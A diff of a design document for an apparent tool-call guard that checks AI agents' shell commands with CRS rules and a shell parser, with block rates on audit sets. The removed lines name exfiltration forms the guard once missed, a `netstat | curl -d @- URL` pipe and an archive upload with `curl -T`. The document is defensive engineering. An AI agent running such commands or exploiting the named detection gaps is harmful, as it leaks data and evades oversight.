@@ -383,23 +383,36 @@ reply and a tool result they apply as before, and every other rule id applies
 everywhere. Skipping 932250 and 932260 (0.5.0) cost nine of 57 hand-written
 attack commands; `cigua-code-safety` now reads a tool call for those classes and
 for what 932235 alone caught, and blocks them
-([bench.md](bench.md#tool-call-command-classes-b643)). Two attack forms that
-only 932235 caught stay open (`netstat -an | curl -d @- URL`, a project archive
-uploaded with `curl -T`): they are the same text as ordinary calls. On the two
-lists of the audits (182 attack and 284 ordinary shell commands, 2026-12-23)
-the guard blocks 179 attacks and 44 ordinary commands with 0.6.0; 29 of the 44
-are other CRS rules (932160, 932370, 932130, 932125, 934110, 942550, 942100:
-`cat /etc/group`, `export PATH=...`, `python3 -c`, `curl -s
-http://localhost:8080/health`), which still apply to tool calls (B644).
+([bench.md](bench.md#tool-call-command-classes-b643)). What the skip set costs is stated where it is defined
+(`toolCallSkipped` in `detector.go`): for a tool call those four rules are
+replaced by the command rules of `cigua-code-safety`, which read less text
+than a rule that matches any pipe to a shell word, and more exactly. On the
+audits' sets, through the whole guard (2026-12-23, main as of `efb9a5f2`
+against this change): 182 of 182 attack commands of the lists blocked (main
+91), 44 of 284 ordinary commands (main 77); all 164 attack commands the third
+audit found allowed are blocked; 27 of the auditor's 338 ordinary commands
+are blocked (main 64). 29 of the 44 are other CRS rules (932160, 932370,
+932130, 932125, 934110, 942550, 942100: `cat /etc/group`, `export PATH=...`,
+`python3 -c`, `curl -s http://localhost:8080/health`), which still apply to
+tool calls (B644); 15 are the command rules, by design.
 
-The tool-call rules of `cigua-code-safety` read a command as the shell does:
-continuations, redirections written against a word, quotes and escapes,
-cleaned and globbed paths, a `cd` or the tool's working-directory argument,
-prefix commands (`sudo`, `busybox`, `stdbuf`), functions and variables the
-call defines, and the files a command of the call wrote, followed to the
-commands after it. The content a tool call writes to a file named as a
-Dockerfile is read with the account rules off, since its `RUN` lines make the
-image's users; a shell command that starts with `RUN` is read like any other.
+The tool-call rules of `cigua-code-safety` read a command with a shell
+parser and follow what each command of the call runs, prints and writes:
+quotes and escapes, redirections, pipelines, groups, loops, functions,
+substitutions, variables with every value they may hold, the working
+directory, wrappers and runners, and the files the call wrote, downloaded,
+decoded or linked. What the reader cannot read counts against the call: a
+command the call hides, a command not read beside a sensitive name, and a
+call too long or too deep to read are findings, and every bound fails closed
+([bench.md](bench.md#tool-call-command-classes-b643) lists the classes, the
+bounds and what is still allowed). There is no exemption for the content of
+a Dockerfile any more.
+
+Static reading of a shell command cannot be complete: a command may take its
+program, its arguments or its code from state that is not in the call. The
+control that does not depend on reading the command is flow control and
+approval of the call ([agent-security.md](agent-security.md)); the command
+rules are the fallback where an agent may use a shell tool without it.
 
 ## Compressed bodies (Content-Encoding)
 
